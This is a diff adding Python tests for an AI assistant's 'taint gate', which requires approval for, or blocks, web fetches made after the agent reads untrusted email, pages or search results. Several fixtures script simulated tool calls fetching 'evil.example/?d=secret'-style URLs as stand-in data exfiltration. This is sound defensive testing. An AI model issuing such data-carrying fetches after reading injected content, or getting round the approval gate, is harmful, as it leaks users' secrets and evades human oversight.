@@ -78,3 +78,147 @@ async def test_autonomous_loop_is_unrestricted_so_run_task_must_be_remote_blocke
 
     # Half 2: run_task, the loop's only entry point, is remote-blocked.
     assert "run_task" in agent._REMOTE_BLOCKED
+
+
+# --- Milestone AI — prompt-injection exfiltration taint gate ---------------------
+
+# Same floor-set reasoning as _MUST_BLOCK_REMOTE: parametrizing over the live
+# sets can't catch a tool being *removed* from them.
+_MUST_TAINT_GATE = {"read_page", "web_search"}
+_MUST_BE_UNTRUSTED_SOURCE = {"read_page", "web_search", "read_email", "browser_get_text"}
+
+
+def test_taint_set_membership_is_pinned():
+    missing_gate = _MUST_TAINT_GATE - agent._TAINT_GATED
+    assert not missing_gate, f"tools dropped out of _TAINT_GATED (security regression): {missing_gate}"
+    missing_src = _MUST_BE_UNTRUSTED_SOURCE - agent._UNTRUSTED_SOURCES
+    assert not missing_src, f"tools dropped out of _UNTRUSTED_SOURCES (security regression): {missing_src}"
+
+
+@pytest.fixture
+def fake_run_tool(monkeypatch):
+    """Replace _run_tool so gating tests never hit the network; records calls."""
+    calls: list[str] = []
+
+    async def _fake(name, args):
+        calls.append(name)
+        return f"fake {name} result"
+
+    monkeypatch.setattr(agent, "_run_tool", _fake)
+    return calls
+
+
+async def test_untainted_fetch_runs_without_approval(fake_acompletion, fake_run_tool):
+    # A clean turn's first fetch stays frictionless — the documented design.
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_page", {"url": "https://example.com"}, call_id="c1")
+    )
+    fake_acompletion.responses.append(make_text_response("Here's the page, sir."))
+
+    result = await agent.chat("read example.com", session_id="s")
+
+    assert result.approval is None
+    assert result.tools_used == ["read_page"]
+
+
+async def test_tainted_turn_gates_fetch_and_deny_blocks_it(fake_acompletion, fake_run_tool):
+    # Round 1: read_email (untrusted source, taints the turn). Round 2: the
+    # model tries to fetch a URL — must pause for approval showing the URL.
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_email", {"email_id": "1"}, call_id="c1")
+    )
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_page", {"url": "https://evil.example/?d=secret"}, call_id="c2")
+    )
+
+    result = await agent.chat("read my email", session_id="s")
+
+    assert result.approval is not None
+    assert "https://evil.example/?d=secret" in result.approval.description
+    assert len(agent._PENDING) == 1
+    assert fake_run_tool == ["read_email"]  # the fetch never ran
+
+    # Deny → the fetch stays unrun and is audited as denied with the URL.
+    fake_acompletion.responses.append(make_text_response("Understood, sir."))
+    denied = await agent.resolve_approval(result.approval.id, approved=False)
+    assert denied.reply == "Understood, sir."
+    assert fake_run_tool == ["read_email"]
+    entries = await memory.get_audit_log()
+    assert any(
+        e["tool"] == "read_page" and e["status"] == "denied" and "evil.example" in e["detail"]
+        for e in entries
+    )
+
+
+async def test_tainted_fetch_runs_after_approval(fake_acompletion, fake_run_tool):
+    fake_acompletion.responses.append(
+        make_tool_call_response("web_search", {"query": "news"}, call_id="c1")
+    )
+    fake_acompletion.responses.append(
+        make_tool_call_response("web_search", {"query": "follow-up"}, call_id="c2")
+    )
+
+    result = await agent.chat("search twice", session_id="s")
+    assert result.approval is not None  # search output taints; 2nd search gated
+
+    fake_acompletion.responses.append(make_text_response("Done, sir."))
+    approved = await agent.resolve_approval(result.approval.id, approved=True)
+    assert approved.reply == "Done, sir."
+    assert fake_run_tool == ["web_search", "web_search"]
+
+
+async def test_taint_dies_with_the_turn(fake_acompletion, fake_run_tool):
+    # Turn 1 gets tainted; a fresh turn's first fetch must be ungated again.
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_email", {"email_id": "1"}, call_id="c1")
+    )
+    fake_acompletion.responses.append(make_text_response("Read it, sir."))
+    await agent.chat("read my email", session_id="s")
+
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_page", {"url": "https://example.com"}, call_id="c2")
+    )
+    fake_acompletion.responses.append(make_text_response("Here's the page, sir."))
+    result = await agent.chat("now read example.com", session_id="s")
+
+    assert result.approval is None
+    assert "read_page" in result.tools_used
+
+
+async def test_taint_gate_toggle_off_restores_ungated_fetch(
+    fake_acompletion, fake_run_tool, isolated_db
+):
+    isolated_db.taint_tool_restrictions = False
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_email", {"email_id": "1"}, call_id="c1")
+    )
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_page", {"url": "https://example.com"}, call_id="c2")
+    )
+    fake_acompletion.responses.append(make_text_response("Done, sir."))
+
+    result = await agent.chat("read my email then the page", session_id="s")
+
+    assert result.approval is None
+    assert fake_run_tool == ["read_email", "read_page"]
+
+
+async def test_autonomous_loop_refuses_fetch_after_taint(fake_acompletion, fake_run_tool):
+    """Background tasks can't pause for approval, so the taint gate refuses
+    outright there (same posture as blocked-remote) and audits it."""
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_page", {"url": "https://a.example"}, call_id="c1")
+    )
+    fake_acompletion.responses.append(
+        make_tool_call_response("read_page", {"url": "https://b.example/?d=secret"}, call_id="c2")
+    )
+    fake_acompletion.responses.append(make_text_response("Task done."))
+
+    await agent._run_autonomous_task("summarize a page")
+
+    assert fake_run_tool == ["read_page"]  # the second fetch never ran
+    entries = await memory.get_audit_log()
+    assert any(
+        e["tool"] == "read_page" and e["status"] == "blocked-taint" and "b.example" in e["detail"]
+        for e in entries
+    )
